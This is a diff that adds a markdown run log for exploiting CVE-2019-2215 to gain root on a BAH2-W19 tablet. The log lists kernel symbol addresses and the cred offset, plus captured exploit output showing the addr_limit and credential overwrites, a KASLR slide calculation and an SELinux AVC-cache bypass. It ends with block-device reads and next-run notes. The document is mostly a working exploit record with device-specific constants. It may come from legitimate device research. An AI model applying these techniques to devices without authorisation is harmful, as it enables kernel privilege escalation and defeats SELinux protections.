@@ -1,0 +1,64 @@
+# BAH2-W19 — CVE-2019-2215 root run (2026-12-11)
+
+- Device: BAH2-W19, 8.0.0.213(OCEC636), kernel 4.4.23+, serial J5JNU18917103668
+- Binary: `unlock/cve-2019-2215_bah2_w19` (patched ANE race-proven binary)
+- Pre-run: rebooted for clean heap; boot_completed=1, uptime 0 min
+  (load average 15.20 at launch; still succeeded)
+- Result: **root on first run, SELinux AVC bypass working, block device readable**
+
+## Constants in effect
+- `fair_sched_class` = 0xffffff8008da8408
+- `avc_cache`        = 0xffffff8009fd8c40
+- delta             = 0x1230838
+- `task_struct.cred` = 0x610
+
+## Captured output (excerpt)
+
+```
+[>] Leak task_struct
+[+] thread is at: 0xffffffdfb8bae200
+[+] @task_struct=0xffffffdfd2abd940
+[+] @stack=ffffffdf90534000
+[+] @thread_info=ffffffdf90534000
+[+] @addr_limit=0xffffffdf90534008, addr_limit=8000000000
+[>] Overwrite addr_limit with 0xfffffffffffffffe
+[-] Can't open '/sys/fs/selinux/policy':  Permission denied
+[-] Could not load policy
+[+] struct_cred is at: 0xffffffdf0fe769c0
+[+] uid=2000, gid=2000
+[+] struct_cred has been overwritten
+[+] uid=0, gid=0
+[+] capabilities are overwritten !
+[+] SECCOMP is already disabled !
+[+] Kaslr offset is: 1072200000
+[+] @avc_cache=ffffff907c1d8c40
+[+] SID=653
+```
+
+## Verification inside the root shell
+
+```
+uid=0(root) gid=0(root) groups=0(root),1004(input),...,3009(readproc) context=u:r:shell:s0
+Enforcing
+u:r:shell:s0
+dd if=/dev/block/mmcblk0p30 of=/dev/null bs=4096 count=1
+  1+0 records in
+  1+0 records out
+  4096 bytes transferred in 0.002 secs (2048000 bytes/sec)
+```
+
+Interpretation:
+- Cred escalated to root; all caps set; seccomp already off.
+- KASLR slide this boot: 0x1072200000; computed avc_cache = 0xffffff907c1d8c40
+  (static 0xffffff8009fd8c40 + slide).
+- `/sys/fs/selinux/policy` is unreadable even as root (stays `u:r:shell:s0`), so the
+  policy-rewrite path fails as expected; the **AVC-cache overwrite path succeeded**,
+  making our SID's checks allow. Consequence: block devices are readable despite
+  `Enforcing` and a `shell:s0` domain.
+- After the exploit process exits, adb returns to `uid=2000(shell)` — root exists only
+  inside the spawned shell (expected).
+
+## Notes / next run
+- Same as ANE: use a fresh boot for each attempt; do not loop. This first run succeeded.
+- For further root-only fact gathering (stock kernel sha256, nvme/USRKEY inspection),
+  reboot and run once with the desired read-only commands piped into the spawned shell.
